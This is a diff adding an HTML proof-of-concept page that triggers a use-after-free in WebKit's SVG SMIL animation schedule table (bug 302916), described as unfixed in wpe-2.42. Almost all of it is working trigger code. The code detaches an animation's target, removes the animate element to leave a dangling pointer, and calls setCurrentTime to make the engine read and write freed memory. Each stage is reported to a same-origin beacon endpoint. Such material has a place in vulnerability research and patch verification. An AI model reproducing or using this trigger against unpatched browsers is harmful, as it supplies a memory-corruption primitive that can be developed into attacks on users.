@@ -1,0 +1,81 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V959A SMIL schedule-table UAF liveness (F1/302916, A)</title>
+</head><body>
+<pre id="out">V959A - SMIL schedule-table raw-pointer UAF liveness (bug 302916, F1; fixed 5e1cddb4e2bf 2025-11-22, unfixed in wpe-2.42). Step-beaconed. NOTE: SVGSMILElement is WTF_MAKE_ISO_ALLOCATED in 2.42 - UAF may crash or be silent; cross-type byte reclaim unlikely.</pre>
+<script>
+(function(){
+  'use strict';
+  var out=document.getElementById('out');
+  function say(s){ try{ out.textContent+='\n'+s; }catch(e){} }
+  var run="r"+Date.now().toString(36)+"-"+Math.random().toString(36).slice(2,8);
+  function bks(stage,body){ var msg=String(body==null?'':body).slice(0,900);
+    try{ var x=new XMLHttpRequest(); x.open('POST','/beacon/V959A-'+stage+'/'+run,false);
+      x.setRequestHeader('Content-Type','text/plain;charset=utf-8'); x.send(msg);}catch(e){}
+    say(stage+': '+msg);
+  }
+  function err(e){ return (e&&e.name)?(e.name+'|'+String(e.message||'').slice(0,160)):String(e); }
+  bks('L','loaded; ua='+navigator.userAgent);
+
+  var NS="http://www.w3.org/2000/svg";
+  bks('S0-PRE','build SVG+SMIL');
+  var svg, gTarget, gAnim, anim;
+  try{
+    svg=document.createElementNS(NS,'svg'); svg.setAttribute('width','200'); svg.setAttribute('height','200');
+    gTarget=document.createElementNS(NS,'g'); gTarget.setAttribute('id','gTarget959');
+    var target=document.createElementNS(NS,'circle'); target.setAttribute('id','tgt959');
+    target.setAttribute('cx','10'); target.setAttribute('cy','10'); target.setAttribute('r','5');
+    gTarget.appendChild(target);
+    gAnim=document.createElementNS(NS,'g'); gAnim.setAttribute('id','gAnim959');
+    anim=document.createElementNS(NS,'animate'); anim.setAttribute('id','anim959');
+    anim.setAttribute('attributeName','r'); anim.setAttribute('href','#tgt959');
+    anim.setAttribute('xlink:href','#tgt959'); anim.setAttribute('dur','10s');
+    anim.setAttribute('repeatCount','indefinite'); anim.setAttribute('fill','freeze');
+    gAnim.appendChild(anim);
+    svg.appendChild(gTarget); svg.appendChild(gAnim);
+    document.body.appendChild(svg);
+    /* drop target ref so WeakPtr m_targetElement can be nulled when gTarget cleared */
+    target = null;
+    bks('S0-OK','svg in DOM; target ref dropped');
+  }catch(e){ bks('S0-THROW',err(e)); bks('DONE','s0-fail'); return; }
+
+  setTimeout(function(){
+    bks('S1-PRE','SMIL schedule tick (100ms)');
+    try{
+      /* keep anim JS ref only for identity; schedule happens internally */
+      var ct = svg.getCurrentTime();
+      bks('S1-OK','getCurrentTime='+ct);
+    }catch(e){ bks('S1-THROW',err(e)); }
+
+    bks('S2-PRE','remove TARGET group (gTarget.textContent="") to null WeakPtr m_targetElement');
+    try{ gTarget.textContent=''; bks('S2-OK','target group cleared'); }
+    catch(e){ bks('S2-THROW',err(e)); }
+
+    bks('S3-PRE','remove <animate> (gAnim.textContent=""); unschedule skipped if m_targetElement null => dangling raw ptr in schedule table');
+    try{ gAnim.textContent=''; bks('S3-OK','animate removed'); }
+    catch(e){ bks('S3-THROW',err(e)); }
+
+    /* No JS ref to anim's DOM node content except maybe wrapper behavior; drop our ref */
+    anim = null;
+    bks('S3B','anim ref nulled');
+
+    bks('S4-PRE','TRIGGER svg.setCurrentTime(getCurrentTime+0.5) -> processScheduledAnimations callback on freed SVGSMILElement (UAF read+write)');
+    try{
+      svg.setCurrentTime(svg.getCurrentTime()+0.5);
+      bks('S4-OK','setCurrentTime returned (no observable crash)');
+    }catch(e){ bks('S4-THROW',err(e)); }
+
+    bks('S5-PRE','fallback: add healthy animate to keep timer finite, wait 250ms');
+    try{
+      var keep=document.createElementNS(NS,'animate');
+      keep.setAttribute('attributeName','width'); keep.setAttribute('dur','2s');
+      keep.setAttribute('repeatCount','indefinite'); svg.appendChild(keep);
+      bks('S5-OK','keep-alive animate added');
+    }catch(e){ bks('S5-THROW',err(e)); }
+
+    setTimeout(function(){ bks('DONE','complete'); }, 250);
+  }, 120);
+})();
+</script></body></html>
